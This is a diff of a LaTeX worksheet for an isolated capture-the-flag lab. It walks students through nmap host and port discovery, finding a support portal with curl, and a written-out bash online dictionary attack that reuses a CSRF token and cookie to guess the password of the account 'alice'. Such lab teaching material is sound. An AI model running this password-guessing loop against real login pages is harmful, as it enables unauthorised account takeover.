@@ -21,6 +21,11 @@
 \definecolor{sualine}{HTML}{D5DBE0}
 \definecolor{suasoft}{HTML}{F3F6F8}
 
+% Shaded, verbatim command / example blocks (multi-line shell)
+\usepackage{listings}
+\lstdefinestyle{g07sh}{basicstyle=\ttfamily\small,backgroundcolor=\color{suasoft},frame=single,rulecolor=\color{sualine},framesep=5pt,xleftmargin=6pt,breaklines=true,columns=fullflexible,keepspaces=true,showstringspaces=false,aboveskip=6pt,belowskip=4pt,literate={~}{{\textasciitilde}}1}
+\lstnewenvironment{shbox}{\lstset{style=g07sh}}{}
+
 % Section headings: bold, dark red, numbered
 \titleformat{\section}{\normalfont\large\bfseries\color{suared}}{\thesection}{0.6em}{}
 \titleformat{\subsection}{\normalfont\bfseries}{}{0em}{}
@@ -68,9 +73,10 @@
 {\color{suared}\rule{\linewidth}{0.8pt}}
 
 \vspace{6pt}
-\rednote{Work only inside the assigned lab network \cmd{10.10.10.0/24}, from your
-Kali workstation, using the synthetic accounts you were given. Do not attack any
-other system, and do not put passwords or tokens into your written answers.}
+\rednote{Work only inside your assigned lab network --- the one your Kali
+workstation is attached to, which routes nowhere else --- and only against the lab
+target. Do not attack any other system, and do not put recovered passwords or
+tokens into your written answers.}
 
 % ---------------- Intro ----------------
 \lettrine[lines=2,findent=2pt,nindent=4pt]{\color{suared}Y}{ou} begin with an
@@ -86,102 +92,186 @@ browser only where a task truly needs it. When you find a value, copy it into th
 collect the point.
 
 % ---------------- 1 ----------------
-\section{General information}
+\section{Mission briefing}
 
-The lab is a small, isolated network. Your \textbf{Kali} workstation is the
-attacker box. One \textbf{target} host runs the fictional company
-\textit{Werkblick Software} and serves two things:
+The lab is a small, isolated network with no route to the internet. Your
+\textbf{Kali} workstation is the attacker box. Somewhere on the lab network sits a
+single \textbf{target} host running the fictional company \textit{Werkblick
+Software}. It exposes two web services:
 
 \begin{itemize}[leftmargin=1.4em,itemsep=1pt,topsep=2pt]
-  \item the \textbf{support portal} on port \cmd{8077}, where customers sign in and
-        read their tickets;
-  \item the \textbf{support assistant} (Open WebUI chat) on port \cmd{8080}.
+  \item a \textbf{support portal}, where customers sign in and read their tickets;
+  \item a \textbf{support assistant} (a chat UI).
 \end{itemize}
 
-Nothing is routed to the internet. Everything you need is on the target at
-\cmd{10.10.10.10}. Do the steps in order; each produces a value you can capture.
-This sheet and the helper scripts are already on your Kali desktop; the scripts
-are in the \cmd{attacks} folder.
+Both are plain HTTP, but neither sits on a standard web port --- part of the job is
+finding them. Nothing here is handed to you: you map the network, locate the
+target, discover its services, reach the portal and recover a customer login, each
+step building on the last. Every value you uncover is a flag.
+
+This sheet and a few helper files are already on your Kali desktop, in the
+\cmd{attacks} folder. Work through the sections in order. The shaded examples show
+you the \emph{technique} on made-up values --- the real values for your lab are
+yours to find, never printed here.
 
 % ---------------- 2 ----------------
 \section{Identify the network}
 
-First find out which network your workstation is on. Open a terminal on Kali and
-enter:
+\textbf{Objective:} the lab network your workstation is on, in CIDR form (an
+address with a \cmd{/24} suffix). This is your first flag.
+
+Every host on the network shares a common address prefix --- that prefix is the
+network. Find your own interface address and the route your traffic takes, then
+work the network out from them. On Kali, \cmd{ip} tells you both:
 
 \begin{enumerate}[leftmargin=1.6em,itemsep=1pt,topsep=2pt]
-  \item \cmd{ip -brief address}
-  \item \cmd{ip route}
+  \item \cmd{ip -brief address} --- your interfaces and their addresses;
+  \item \cmd{ip route} --- the network your traffic uses.
 \end{enumerate}
 
-The first command lists your interfaces and their addresses; the second shows the
-network your traffic uses. Read off the network in CIDR form (an address followed
-by \cmd{/24}).
+\textit{Example (not your lab).} If \cmd{ip -brief address} showed an interface
+holding \cmd{172.20.9.37/24}, the \cmd{/24} tells you the first three octets are
+the network and the last is the host, so the network in CIDR form would be:
 
-\figplaceholder{Kali showing its own address and the lab network.}
+\begin{shbox}
+172.20.9.0/24
+\end{shbox}
+
+Read the equivalent off your \emph{own} output --- your lab uses different numbers.
+
+\figplaceholder{Kali showing its own address and the network it is on.}
 \figcap{1}{The workstation's address and the lab network.}
 
-\textbf{Capture:} the lab network in CIDR form is your first flag.
+\textbf{Capture:} the lab network in CIDR form.
 
 % ---------------- 3 ----------------
 \section{Discover hosts and open ports}
 
-Now find the other host and the services it runs. Use \cmd{nmap} from Kali:
+\textbf{Objective:} find the target host, then its \textbf{two web-service ports}.
+Each service port is a flag.
 
-\begin{enumerate}[leftmargin=1.6em,itemsep=1pt,topsep=2pt]
-  \item \cmd{nmap -sn 10.10.10.0/24}
-  \item \cmd{nmap -sV 10.10.10.10}
-\end{enumerate}
-
-Explanation of the parameters:
+Work in three steps --- find the live hosts, pick out the target, then scan and
+fingerprint its ports. Here are the commands; fill in the values you discover (your
+network from the previous section, then the target's address):
 
 \begin{description}[leftmargin=2.4em,style=nextline,itemsep=1pt,topsep=2pt]
-  \item[\cmd{-sn}] Host discovery only (a ``ping sweep''): list which addresses
-        answer, without scanning their ports.
-  \item[\cmd{-sV}] Scan the host's ports and ask each open service which software
-        and version it is.
+  \item[\cmd{nmap -sn <your-network>}] Host discovery (a ``ping sweep''): lists
+        which addresses are up, without scanning their ports. The address that is
+        not your own Kali box is the target.
+  \item[\cmd{nmap -p- <target-ip>}] Scan \emph{all} 65535 ports of the target. This
+        matters here: the Werkblick services are not on the usual web ports, and a
+        plain \cmd{nmap} checks only the 1000 commonest --- so \cmd{-p-} is what
+        keeps you from missing the portal.
+  \item[\cmd{nmap -sV -p <ports> <target-ip>}] Probe just the open ports you found
+        and report which software and version each one runs.
 \end{description}
 
-The scan shows the target and its open ports. Note the two service ports.
+\textit{Example (not your lab).} An all-ports scan of some host lists one row per
+open port --- here an \cmd{ssh} service plus two \cmd{http} services on high,
+non-obvious port numbers:
 
-\figplaceholder{nmap service scan of the target host.}
+\begin{shbox}
+PORT      STATE  SERVICE
+22/tcp    open   ssh
+7001/tcp  open   http
+9300/tcp  open   http
+\end{shbox}
+
+The two HTTP ports are the captures. Your target's numbers will be different --- and
+a lazy scan will not reveal them.
+
+\figplaceholder{A full nmap scan of the target, revealing its services.}
 \figcap{2}{Open ports and services on the target.}
 
-\textbf{Capture:} each open service port is a flag.
+\textbf{Capture:} each of the target's two web-service ports.
 
 % ---------------- 4 ----------------
 \section{Reach the support portal}
 
-Confirm the portal answers before you try to sign in. From Kali:
+\textbf{Objective:} work out which of the two web ports is the \textbf{support
+portal}, and confirm it answers.
 
-\cmdbox{curl -s http://10.10.10.10:8077/support | head}
+One of the two web services is the customer portal, the other is the assistant
+chat. The portal serves a sign-in page under the path \cmd{/support}. Fetch each
+port with \cmd{curl} and look at what comes back:
 
-You should see the sign-in page's HTML. The portal expects a \textbf{username}
-and a \textbf{password}. One customer account on this portal --- \cmd{alice} ---
-uses a password that appears on a short list of likely guesses. That is the
-account you will break into next.
+\begin{shbox}
+curl -s http://<target-ip>:<web-port>/support | head
+\end{shbox}
+
+The port that returns a sign-in form --- an HTML page with a username and password
+field --- is the portal. Note that port; you will aim the rest of the exercise at
+it. The portal expects a \textbf{username} and a \textbf{password}, and the account
+you are going to break into is the customer \cmd{alice}.
 
 % ---------------- 5 ----------------
 \section{Recover alice's password}
 
-The \cmd{alice} account's password is a common, guessable one. Try a short
-list of candidate passwords against the login, using the helper script on Kali:
+\textbf{Objective:} recover the password for the customer account \cmd{alice}.
+There is no ready-made cracker on your desktop --- you run the attack yourself from
+the steps below. What you are given is a short list of likely passwords,
+\cmd{\textasciitilde{}/Desktop/attacks/candidate-passwords.txt}. The plan is an
+\textbf{online dictionary attack}: try each candidate at the login until one is
+accepted.
 
-\cmdbox{cd \textasciitilde{}/Desktop/attacks \&\& ./crack\_login.sh alice}
+\subsection*{How the login works}
 
-It reads a bundled list of candidate passwords (\cmd{candidate-passwords.txt}) and tries each
-one against the portal's login, stopping when one works. Explanation:
+The login is not a single request. The sign-in page plants a one-time \textbf{CSRF
+token} in a \cmd{<meta>} tag and sets a \textbf{session cookie}; signing in is a
+JSON POST that must send that token back in an \cmd{X-CSRF-Token} header, with the
+cookie. A wrong password returns HTTP \cmd{401}, the correct one HTTP \cmd{200}. The
+portal only changes the token when a login \emph{succeeds}, so you fetch the token
+and cookie \textbf{once} and reuse them for every guess.
 
-\begin{description}[leftmargin=2.4em,style=nextline,itemsep=1pt,topsep=2pt]
-  \item[\cmd{alice}] The username to test --- the customer account you are breaking into.
-  \item[\cmd{candidate-passwords.txt}] The list of passwords to try (passed automatically; you
-        can give your own list as a second argument).
-\end{description}
+\subsection*{The attack, step by step}
 
-When a password works, the script prints the account and the password it found.
+Everywhere you see \cmd{<target-ip>:<port>}, put in the portal's address and the
+port you found. First, get a token and save the cookie to a file called \cmd{jar}:
 
-\figplaceholder{The script reporting the cracked password.}
-\figcap{3}{alice's password recovered from the candidate list.}
+\begin{shbox}
+tok=$(curl -s -c jar http://<target-ip>:<port>/support \
+      | grep -oP '(?<=name="csrf" content=")[^"]+')
+\end{shbox}
+
+\cmd{curl -s} fetches the page quietly, \cmd{-c jar} saves the session cookie, the
+\cmd{grep} pulls the token value out of the \cmd{<meta>} tag, and \cmd{tok=\$(...)}
+stores it. Now try \emph{one} password and print only the HTTP status, so you can
+tell success from failure:
+
+\begin{shbox}
+curl -s -o /dev/null -w '%{http_code}\n' -b jar \
+     -X POST http://<target-ip>:<port>/support/api/login \
+     -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
+     --data '{"name":"alice","password":"test123"}'
+\end{shbox}
+
+\cmd{-b jar} sends the cookie back, \cmd{-o /dev/null} discards the page body,
+\cmd{-w} prints just the status code, the two \cmd{-H} flags add the token and the
+JSON content type, and \cmd{--data} is the login body. A wrong password such as
+\cmd{test123} prints \cmd{401}.
+
+\subsection*{Automate it over the list}
+
+Rather than editing the password by hand each time, loop over every line of the
+candidate file and stop at the first \cmd{200}:
+
+\begin{shbox}
+while read -r pw; do
+  code=$(curl -s -o /dev/null -w '%{http_code}' -b jar \
+         -X POST http://<target-ip>:<port>/support/api/login \
+         -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
+         --data "{\"name\":\"alice\",\"password\":\"$pw\"}")
+  echo "$code  $pw"
+  [ "$code" = 200 ] && { echo "==> found: $pw"; break; }
+done < ~/Desktop/attacks/candidate-passwords.txt
+\end{shbox}
+
+Run it. Every wrong candidate prints \cmd{401}; the one that prints \cmd{200} is
+\cmd{alice}'s password --- and that value is your flag. The sheet does not give it
+to you; you read it off your own run.
+
+\figplaceholder{Your own loop trying the candidates and stopping on HTTP 200.}
+\figcap{3}{alice's password recovered with your own online dictionary attack.}
 
 \textbf{Capture:} the recovered password is a flag. (Do not write it into your
 report --- submit it on the CTF page only.)
